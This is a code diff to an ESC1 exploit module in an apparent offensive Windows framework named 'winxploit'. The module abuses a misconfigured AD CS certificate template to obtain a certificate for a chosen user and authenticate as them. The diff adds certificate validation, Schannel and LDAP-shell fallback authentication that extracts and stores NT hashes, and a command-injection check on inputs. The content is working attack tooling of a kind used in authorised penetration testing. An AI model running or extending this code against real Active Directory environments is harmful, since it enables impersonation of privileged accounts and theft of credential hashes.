@@ -64,6 +64,7 @@ from winxploit.core.module_result import (
     ModuleResult,
 )
 from winxploit.modules.ad.adcs.certipy_wrapper import CertipyWrapper
+from winxploit.utils.locale import sanitize_command_arg
 
 
 class ESC1Module(BaseModule):
@@ -285,6 +286,7 @@ class ESC1Module(BaseModule):
                 template=template_name,
                 upn=target_user,
                 scheme=scheme,
+                key_size=2048,
             )
 
             if req_result.errors:
@@ -316,9 +318,9 @@ class ESC1Module(BaseModule):
             output_lines.append("")
 
             # ------------------------------------------------------------------
-            # Step 2: Authenticate with certificate via PKINIT
+            # Step 2: Validate certificate before authentication
             # ------------------------------------------------------------------
-            output_lines.append("[*] Step 2: Authenticating with certificate via PKINIT ...")
+            output_lines.append("[*] Step 2: Validating obtained certificate ...")
 
             if not req_result.pfx_path:
                 output_lines.append(
@@ -328,6 +330,29 @@ class ESC1Module(BaseModule):
                     error="Certificate was issued but PFX path could not be determined",
                     output="\n".join(output_lines),
                 )
+
+            pfx_check = CertipyWrapper.validate_pfx(req_result.pfx_path)
+            if pfx_check.errors:
+                for err in pfx_check.errors:
+                    output_lines.append(f"[!] PFX validation: {err}")
+            if pfx_check.key_size:
+                output_lines.append(
+                    f"[*]   Key: {pfx_check.key_type} {pfx_check.key_size} bits"
+                )
+            if pfx_check.subject:
+                output_lines.append(f"[*]   Subject: {pfx_check.subject}")
+            if pfx_check.expired:
+                output_lines.append("[!] WARNING: Certificate is expired")
+            if pfx_check.weak_key:
+                output_lines.append(
+                    f"[!] WARNING: Key size {pfx_check.key_size} bits is below 2048"
+                )
+            output_lines.append("")
+
+            # ------------------------------------------------------------------
+            # Step 3: Authenticate with certificate via PKINIT
+            # ------------------------------------------------------------------
+            output_lines.append("[*] Step 3: Authenticating with certificate via PKINIT ...")
 
             auth_result = await wrapper.auth(
                 session,
@@ -367,9 +392,37 @@ class ESC1Module(BaseModule):
                     ))
             else:
                 output_lines.append(
-                    "[-] PKINIT authentication failed -- certificate may still "
-                    "be valid for manual use"
+                    "[-] PKINIT authentication failed -- attempting fallback methods ..."
                 )
+                # Try Schannel / LDAP shell fallback
+                fallback_result = await wrapper._try_schannel_auth(
+                    session, req_result.pfx_path, auth_result
+                )
+                if not fallback_result.success:
+                    fallback_result = await wrapper._try_ldap_shell_auth(
+                        session, req_result.pfx_path, fallback_result
+                    )
+                if fallback_result.success:
+                    output_lines.append(
+                        "[+] Fallback authentication succeeded!"
+                    )
+                    auth_result = fallback_result
+                    if auth_result.nt_hash:
+                        output_lines.append(
+                            f"[+]   NT hash: {auth_result.nt_hash}"
+                        )
+                        credentials.append(CredentialInfo(
+                            cred_type="ntlm_hash",
+                            domain=domain,
+                            username=auth_result.username or target_user,
+                            value=auth_result.nt_hash,
+                            source=f"ESC1 Schannel/LDAP fallback via '{template_name}'",
+                        ))
+                else:
+                    output_lines.append(
+                        "[-] All authentication methods failed -- "
+                        "certificate may still be valid for manual use"
+                    )
 
             # ------------------------------------------------------------------
             # Summary
@@ -430,11 +483,30 @@ class ESC1Module(BaseModule):
     # ======================================================================
 
     def _build_wrapper(self) -> CertipyWrapper:
-        """Construct a CertipyWrapper from current module options."""
+        """Construct a CertipyWrapper from current module options.
+
+        Validates all string options through ``sanitize_command_arg`` to
+        reject command-injection payloads before they reach shell execution.
+        """
+        # Validate inputs to reject injection payloads early
+        target = self.get_option("RHOST")
+        domain = self.get_option("DOMAIN")
+        username = self.get_option("USERNAME")
+        password = self.get_option("PASSWORD")
+        ntlm_hash = self.get_option("NTLM_HASH")
+
+        sanitize_command_arg(target)
+        sanitize_command_arg(domain)
+        sanitize_command_arg(username)
+        if password:
+            sanitize_command_arg(password)
+        if ntlm_hash:
+            sanitize_command_arg(ntlm_hash)
+
         return CertipyWrapper(
-            target=self.get_option("RHOST"),
-            domain=self.get_option("DOMAIN"),
-            username=self.get_option("USERNAME"),
-            password=self.get_option("PASSWORD"),
-            ntlm_hash=self.get_option("NTLM_HASH"),
+            target=target,
+            domain=domain,
+            username=username,
+            password=password,
+            ntlm_hash=ntlm_hash,
         )
